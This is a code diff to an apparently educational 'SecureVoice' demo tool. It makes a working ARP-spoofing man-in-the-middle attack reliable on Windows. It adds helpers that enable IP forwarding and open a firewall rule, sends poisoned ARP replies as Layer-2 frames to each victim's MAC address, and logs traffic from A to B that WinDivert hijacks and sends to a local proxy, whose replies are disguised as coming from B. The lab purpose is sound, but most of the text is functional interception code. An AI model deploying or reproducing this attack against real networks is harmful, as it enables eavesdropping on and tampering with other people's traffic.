@@ -26,16 +26,112 @@
 # lab mode if it fails. This is a limitation of the network, not of the code.
 
 import socket
+import subprocess
 import threading
 import time
 
 import config
 
+
+# ---- Windows Firewall helper -----------------------------------------------
+# When WinDivert re-injects A's hijacked packet addressed to our proxy port, it
+# still passes through the Windows Firewall before reaching our listening socket.
+# The default inbound policy can silently DROP it, which looks exactly like "A
+# timed out". We add a temporary allow-rule for the proxy port while attacking,
+# and delete it on teardown. Best-effort: never fatal if netsh is unavailable.
+_FIREWALL_RULE_NAME = "SecureVoiceMITMProxy"
+
+
+def open_firewall(port, on_log=print):
+    try:
+        subprocess.run(
+            ["netsh", "advfirewall", "firewall", "add", "rule",
+             "name=" + _FIREWALL_RULE_NAME, "dir=in", "action=allow",
+             "protocol=TCP", "localport=" + str(port)],
+            capture_output=True, text=True, check=False,
+            creationflags=getattr(subprocess, "CREATE_NO_WINDOW", 0))
+        on_log("Opened Windows Firewall for proxy port " + str(port)
+               + " (so A's redirected packets can reach the proxy).")
+    except Exception as error:
+        on_log("Could not add firewall rule (continuing anyway): " + str(error))
+
+
+def close_firewall(on_log=print):
+    try:
+        subprocess.run(
+            ["netsh", "advfirewall", "firewall", "delete", "rule",
+             "name=" + _FIREWALL_RULE_NAME],
+            capture_output=True, text=True, check=False,
+            creationflags=getattr(subprocess, "CREATE_NO_WINDOW", 0))
+    except Exception:
+        pass
+
+
+# ---- IP forwarding helper --------------------------------------------------
+# THE crucial step for a real ARP-spoof MITM on Windows.
+#
+# When A's traffic is diverted to C by ARP spoofing, the frame arrives at C's NIC
+# (L2 dst = C's MAC) but the IP destination is still B. By default Windows is NOT
+# a router: a packet whose destination IP is not C's own is simply DROPPED, before
+# our WinDivert redirect can act on it. That looks exactly like "A timed out" and
+# no ">> ...ARRIVED at C" line ever prints.
+#
+# Enabling IP forwarding makes Windows process transit packets, so the diverted
+# A->B packet travels up through the stack where WinDivert can catch and redirect
+# it to our proxy. We turn it on when the attack starts and off on teardown.
+#
+# Set-NetIPInterface -Forwarding Enabled takes effect immediately (no reboot),
+# unlike the IPEnableRouter registry switch. Best-effort: never fatal.
+
+def _run_powershell(script):
+    return subprocess.run(
+        ["powershell", "-NoProfile", "-NonInteractive", "-Command", script],
+        capture_output=True, text=True, check=False,
+        creationflags=getattr(subprocess, "CREATE_NO_WINDOW", 0))
+
+
+def enable_ip_forwarding(on_log=print):
+    """Turn C into a router so diverted transit packets are not dropped.
+
+    Returns True if forwarding is enabled on at least one interface.
+    """
+    try:
+        # Enable on every connected interface; the diverted traffic may arrive on
+        # Wi-Fi or Ethernet and we don't know which index in advance.
+        result = _run_powershell(
+            "Set-NetIPInterface -AddressFamily IPv4 -Forwarding Enabled "
+            "-ErrorAction SilentlyContinue; "
+            "(Get-NetIPInterface -AddressFamily IPv4 "
+            "| Where-Object Forwarding -eq 'Enabled' | Measure-Object).Count")
+        count = (result.stdout or "").strip().splitlines()
+        enabled = bool(count and count[-1].strip() not in ("", "0"))
+        if enabled:
+            on_log("IP forwarding ENABLED on this laptop - diverted A->B packets "
+                   "will now be processed (not dropped) so the proxy can catch them.")
+        else:
+            on_log("WARNING: could not confirm IP forwarding is on. Without it, "
+                   "Windows drops the hijacked A->B packet and A will time out.")
+        return enabled
+    except Exception as error:
+        on_log("Could not enable IP forwarding (continuing anyway): " + str(error))
+        return False
+
+
+def disable_ip_forwarding(on_log=print):
+    """Restore the normal (non-routing) state when the attack stops."""
+    try:
+        _run_powershell(
+            "Set-NetIPInterface -AddressFamily IPv4 -Forwarding Disabled "
+            "-ErrorAction SilentlyContinue")
+        on_log("IP forwarding disabled - laptop restored to normal.")
+    except Exception:
+        pass
+
 # ---- optional heavy dependencies -------------------------------------------
 # We import these lazily/safely so the GUI can still open (and run localhost mode)
 # even if scapy / pydivert / Npcap are not installed.
 try:
-    from scapy.all import ARP, Ether, srp, send, getmacbyip, conf
+    from scapy.all import ARP, Ether, srp, send, sendp, getmacbyip, conf
     conf.verb = 0
     SCAPY_OK = True
     SCAPY_ERROR = ""
@@ -181,10 +277,15 @@ class ArpSpoofer:
 
     def _poison_once(self):
         # op=2 is an ARP "reply" (unsolicited = gratuitous ARP).
+        # Send a proper Layer-2 frame addressed straight to each victim's MAC
+        # (sendp + Ether(dst=...)), not a bare L3 send - otherwise scapy warns and
+        # Windows may not deliver the poison to the right host at all.
         # Tell A: "B's IP (psrc) is at our MAC" (hwsrc defaults to our real MAC).
-        send(ARP(op=2, pdst=self.ip_a, hwdst=self.mac_a, psrc=self.ip_b), verbose=0)
+        sendp(Ether(dst=self.mac_a) / ARP(op=2, pdst=self.ip_a, hwdst=self.mac_a,
+                                          psrc=self.ip_b), verbose=0)
         # Tell B: "A's IP is at our MAC".
-        send(ARP(op=2, pdst=self.ip_b, hwdst=self.mac_b, psrc=self.ip_a), verbose=0)
+        sendp(Ether(dst=self.mac_b) / ARP(op=2, pdst=self.ip_b, hwdst=self.mac_b,
+                                          psrc=self.ip_a), verbose=0)
 
     def _loop(self):
         while not self._stop.is_set():
@@ -216,10 +317,10 @@ class ArpSpoofer:
             return
         try:
             for _ in range(5):
-                send(ARP(op=2, pdst=self.ip_a, hwdst=self.mac_a,
-                         psrc=self.ip_b, hwsrc=self.mac_b), verbose=0)
-                send(ARP(op=2, pdst=self.ip_b, hwdst=self.mac_b,
-                         psrc=self.ip_a, hwsrc=self.mac_a), verbose=0)
+                sendp(Ether(dst=self.mac_a) / ARP(op=2, pdst=self.ip_a, hwdst=self.mac_a,
+                                                  psrc=self.ip_b, hwsrc=self.mac_b), verbose=0)
+                sendp(Ether(dst=self.mac_b) / ARP(op=2, pdst=self.ip_b, hwdst=self.mac_b,
+                                                  psrc=self.ip_a, hwsrc=self.mac_a), verbose=0)
                 time.sleep(0.2)
             self.on_log("Restored A's and B's ARP caches to normal.")
         except Exception as error:
@@ -273,6 +374,8 @@ class TransparentRedirect:
 
         self.on_log("WinDivert redirect active:  A->B:" + str(self.victim_port)
                     + "  =>  local proxy :" + str(self.proxy_port))
+        in_count = 0          # hijacked A->B packets that actually reached us
+        out_count = 0         # proxy replies we disguised as coming from B
         try:
             for packet in self._divert:
                 if self._stop:
@@ -280,11 +383,18 @@ class TransparentRedirect:
                 if (packet.is_inbound and packet.dst_addr == self.b_ip
                         and packet.dst_port == self.victim_port):
                     # Hijacked A->B packet: send it to our local proxy instead.
+                    in_count += 1
+                    if in_count == 1:
+                        self.on_log("    >> First hijacked A->B packet ARRIVED at C "
+                                    "- the ARP spoof is working, redirecting to proxy.")
                     packet.dst_addr = self.c_ip
                     packet.dst_port = self.proxy_port
                 elif (packet.is_outbound and packet.src_addr == self.c_ip
                       and packet.src_port == self.proxy_port):
                     # Proxy's reply to A: disguise it as coming from B.
+                    out_count += 1
+                    if out_count == 1:
+                        self.on_log("    << First proxy reply sent back to A disguised as B.")
                     packet.src_addr = self.b_ip
                     packet.src_port = self.victim_port
                 # pydivert recalculates the IP/TCP checksums on send() for us.
@@ -296,6 +406,10 @@ class TransparentRedirect:
     def start(self):
         if not PYDIVERT_OK:
             raise RuntimeError("pydivert is required for the redirect: " + PYDIVERT_ERROR)
+        # Must come BEFORE the redirect: without IP forwarding, Windows drops the
+        # diverted A->B transit packet and WinDivert never sees it (A times out).
+        enable_ip_forwarding(self.on_log)
+        open_firewall(self.proxy_port, self.on_log)
         self._stop = False
         self._thread = threading.Thread(target=self._loop, daemon=True)
         self._thread.start()
@@ -308,6 +422,8 @@ class TransparentRedirect:
             except Exception:
                 pass
             self._divert = None
+        close_firewall(self.on_log)
+        disable_ip_forwarding(self.on_log)
         if self._thread is not None:
             self._thread.join(timeout=3)
             self._thread = None
